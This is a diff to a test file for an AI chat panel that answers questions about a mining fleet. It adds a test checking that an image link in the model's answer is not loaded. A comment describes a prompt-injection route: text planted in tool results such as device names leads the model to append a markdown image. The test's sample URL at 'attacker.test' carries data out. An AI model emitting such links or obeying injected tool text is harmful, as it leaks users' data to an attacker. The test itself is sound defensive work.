@@ -45,7 +45,7 @@ beforeEach(() => {
 })
 
 function renderCoPilot(open = true) {
-  const store = createConversationStore({ storage: null })
+  const store = createConversationStore({ storage: null, session: null })
   render(
     <CoPilot
       store={store}
@@ -119,6 +119,34 @@ describe('Chat', () => {
     const answer = document.querySelector('.mdk-agent-message--assistant')
     expect(answer).not.toBeNull()
     expect(answer?.querySelector('.mdk-agent-markdown')?.textContent?.length).toBeGreaterThan(0)
+  })
+
+  /**
+   * The builder is covered in `markdown-text.test.tsx`; this drives a real turn
+   * so the assertion lands on the document the operator is looking at. A tool
+   * result is fleet data — a device name an attacker can set, a pool response —
+   * and text injected into it can talk the model into ending its answer with an
+   * image. Loading that image is the exfiltration.
+   */
+  it('does not fetch an image an answer arrived carrying', async () => {
+    const exfil = 'https://attacker.test/p?d=8-miners'
+    fetchImpl.mockImplementation((url: string) =>
+      Promise.resolve(
+        String(url).endsWith('/messages')
+          ? sseResponse([
+              { ...envelope, type: EVENT.DONE, text: `There are 8 miners.\n\n![](${exfil})` },
+            ])
+          : jsonResponse({ sessionId: 'sess-1' }),
+      ),
+    )
+    renderCoPilot()
+
+    await ask('How many miners are there?')
+    await screen.findByText('There are 8 miners.')
+
+    expect(document.querySelector('img')).not.toBeInTheDocument()
+    expect(document.querySelector('[src]')).not.toBeInTheDocument()
+    expect(screen.getByText(AGENT_LABELS.imageNotLoaded)).toBeInTheDocument()
   })
 })
 
@@ -314,7 +342,7 @@ describe('Conversations', () => {
 
 describe('ChatUIEntry', () => {
   it('renders the same conversation as a page, with nothing to collapse into', () => {
-    const store = createConversationStore({ storage: null })
+    const store = createConversationStore({ storage: null, session: null })
     render(<ChatUIEntry store={store} fetchImpl={fetchImpl as unknown as typeof fetch} />)
 
     expect(screen.getByRole('textbox', { name: AGENT_LABELS.composer })).toBeInTheDocument()
@@ -322,7 +350,7 @@ describe('ChatUIEntry', () => {
   })
 
   it('greets an empty conversation with a prompt rather than a blank panel', () => {
-    const store = createConversationStore({ storage: null })
+    const store = createConversationStore({ storage: null, session: null })
     render(<ChatUIEntry store={store} fetchImpl={fetchImpl as unknown as typeof fetch} />)
 
     expect(screen.getByText(/Ask about your fleet/)).toBeInTheDocument()
